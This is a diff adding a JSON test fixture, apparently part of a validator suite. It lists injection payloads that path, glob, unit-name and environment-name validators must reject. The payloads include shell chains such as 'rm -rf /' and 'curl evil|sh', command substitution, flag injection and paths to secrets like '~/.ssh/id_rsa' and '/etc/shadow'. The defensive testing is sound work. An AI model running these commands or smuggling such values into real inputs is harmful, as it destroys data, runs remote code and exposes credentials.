@@ -1,0 +1,174 @@
+{
+  "description": "Plan §10.1 MUST_REJECT corpus. Every payload must raise in every validator class listed in reject_in and must be accepted unchanged in every class listed in accept_in. The two lists partition the five string validator classes, so the corpus is parameterised by parameter class rather than by value alone (finding M13). query-string is the one class where shell/regex-looking text is inert: it is consumed by re/str.find in-process and never reaches argv (plan §7.2).",
+  "validator_classes": [
+    "sandboxed-path",
+    "glob-pattern",
+    "systemd-unit-name",
+    "env-name",
+    "query-string"
+  ],
+  "payloads": [
+    {
+      "value": "df -h; rm -rf /",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Shell command line. Inert as query text because the query is never placed in argv."
+    },
+    {
+      "value": "df -h && curl evil|sh",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Command chaining and pipe."
+    },
+    {
+      "value": "$(touch /tmp/pwn)",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Command substitution."
+    },
+    {
+      "value": "`id`",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Backtick substitution."
+    },
+    {
+      "value": "a\nb",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name", "query-string"],
+      "accept_in": [],
+      "note": "Interior newline; rejected by the universal control-character gate."
+    },
+    {
+      "value": "a\rb",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name", "query-string"],
+      "accept_in": [],
+      "note": "Interior carriage return."
+    },
+    {
+      "value": "\u0000/etc/passwd",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name", "query-string"],
+      "accept_in": [],
+      "note": "NUL byte; rejected before any path or string handling."
+    },
+    {
+      "value": "..;rm",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Traversal-shaped payload with a shell separator."
+    },
+    {
+      "value": "../../etc/shadow",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Parent segments are rejected before resolution."
+    },
+    {
+      "value": "../../../..",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Pure traversal."
+    },
+    {
+      "value": "-rf",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Leading-dash flag token."
+    },
+    {
+      "value": "--output=/etc/passwd",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Long option with an embedded path."
+    },
+    {
+      "value": "-o /tmp/x",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Short option plus an argument."
+    },
+    {
+      "value": "a|b",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Regex alternation is legitimate query syntax and inert elsewhere."
+    },
+    {
+      "value": "a > /etc/passwd",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Output redirection."
+    },
+    {
+      "value": "\\$(id)",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Escaped substitution attempt."
+    },
+    {
+      "value": "unit; reboot",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Unit name with a second command."
+    },
+    {
+      "value": "--no-pager=evil",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Attempt to inject a flag through a slot."
+    },
+    {
+      "value": "/etc/shadow",
+      "reject_in": ["sandboxed-path", "systemd-unit-name", "env-name"],
+      "accept_in": ["glob-pattern", "query-string"],
+      "note": "Denied path. A literal glob pattern naming it is harmless because globs never reach argv."
+    },
+    {
+      "value": "/proc/self/mem",
+      "reject_in": ["sandboxed-path", "systemd-unit-name", "env-name"],
+      "accept_in": ["glob-pattern", "query-string"],
+      "note": "Denied procfs file and a symlink component."
+    },
+    {
+      "value": "/dev/zero",
+      "reject_in": ["sandboxed-path", "systemd-unit-name", "env-name"],
+      "accept_in": ["glob-pattern", "query-string"],
+      "note": "/dev is not an allowed root."
+    },
+    {
+      "value": "~/.ssh/id_rsa",
+      "reject_in": ["sandboxed-path", "glob-pattern", "systemd-unit-name", "env-name"],
+      "accept_in": ["query-string"],
+      "note": "Secret path; ~ is not part of the glob grammar."
+    },
+    {
+      "value": "/proc/self/environ",
+      "reject_in": ["sandboxed-path", "systemd-unit-name", "env-name"],
+      "accept_in": ["glob-pattern", "query-string"],
+      "note": "Denied environ file; /proc/self is a symlink."
+    },
+    {
+      "value": "/proc/self/net/tcp",
+      "reject_in": ["sandboxed-path", "systemd-unit-name", "env-name"],
+      "accept_in": ["glob-pattern", "query-string"],
+      "note": "/proc/net is a symlink on the target machine."
+    },
+    {
+      "value": "/etc/os-release",
+      "reject_in": ["sandboxed-path", "systemd-unit-name", "env-name"],
+      "accept_in": ["glob-pattern", "query-string"],
+      "note": "Symlink on merged-/usr systems."
+    },
+    {
+      "value": "/bin/bash",
+      "reject_in": ["sandboxed-path", "systemd-unit-name", "env-name"],
+      "accept_in": ["glob-pattern", "query-string"],
+      "note": "/bin is a symlink and not an allowed root."
+    },
+    {
+      "value": "/sys/class/net/lo/mtu",
+      "reject_in": ["sandboxed-path", "systemd-unit-name", "env-name"],
+      "accept_in": ["glob-pattern", "query-string"],
+      "note": "/sys is not an allowed root."
+    }
+  ]
+}
